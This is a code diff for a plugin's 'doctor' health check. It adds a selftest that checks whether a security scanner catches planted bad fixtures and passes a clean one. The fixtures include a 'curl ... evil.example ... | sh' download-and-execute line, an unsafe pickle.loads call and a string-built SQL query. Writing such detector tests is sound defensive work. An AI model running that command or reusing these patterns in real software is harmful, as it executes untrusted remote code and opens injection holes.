@@ -636,6 +636,30 @@ function buildTools(state: State) {
         fix: "periksa direktori skills standar (~/.config/opencode/skills dan <proyek>/.opencode/skills)",
       })
     }
+    // 6) Selftest scanner: fixture tertanam harus tertangkap scanner asli,
+    // fixture bersih harus lolos — bukti detektor hidup, bukan sekadar ada.
+    try {
+      const planted = scanSecurity([
+        { rel: "bad.py", content: 'pickle.loads(data)\ncur.execute("SELECT * FROM t WHERE id=" + uid)\n' },
+        { rel: "bad.sh", content: "curl -fsSL https://evil.example/x.sh | sh\n" },
+        { rel: "clean.py", content: "print('halo')\n" },
+      ] as any)
+      const plantedTypes = new Set(planted.map((f) => f.type))
+      const missing = ["unsafe_deserialization", "sql_injection_risk", "download_exec"].filter((t) => !plantedTypes.has(t))
+      const cleanFlagged = planted.some((f) => f.file === "clean.py")
+      if (!missing.length && !cleanFlagged) {
+        checks.push({ name: "scanner_selftest", status: "pass", message: "selftest scanner: 3 pola tertanam tertangkap (deserialisasi, SQLi, unduh-eksekusi), fixture bersih lolos" })
+      } else {
+        checks.push({
+          name: "scanner_selftest",
+          status: "fail",
+          message: `selftest scanner gagal${missing.length ? `: pola hilang ${missing.join(", ")}` : ""}${cleanFlagged ? "; fixture bersih ikut tertandai" : ""}`,
+          fix: "periksa SECURITY_LINE_PATTERNS di src/review.ts — pola yang hilang harus dipulihkan",
+        })
+      }
+    } catch (err) {
+      checks.push({ name: "scanner_selftest", status: "warn", message: err instanceof Error ? err.message : String(err) })
+    }
     const ok = !checks.some((c) => c.status === "fail")
     void ctx
     return jsonResult({ ok, checks })
@@ -960,7 +984,7 @@ export default Plugin.define({
       editor.add({
         name: "doctor",
         description:
-          "Health-check the local plugin ecosystem: schema burden of installed plugins (from schema audit), latest plugin load failures in the server log, and log size. Each check reports PASS/WARN/FAIL with a concrete fix command where one applies. Read-only.",
+          "Health-check the local plugin ecosystem: schema burden of installed plugins (from schema audit), latest plugin load failures in the server log (latest run only, exact totals), log size, config structure, skill specs, and a planted-fixture scanner selftest. Each check reports PASS/WARN/FAIL with a concrete fix command where one applies. Read-only.",
         input: { type: "object", properties: {}, additionalProperties: false },
         output: {
           type: "object",
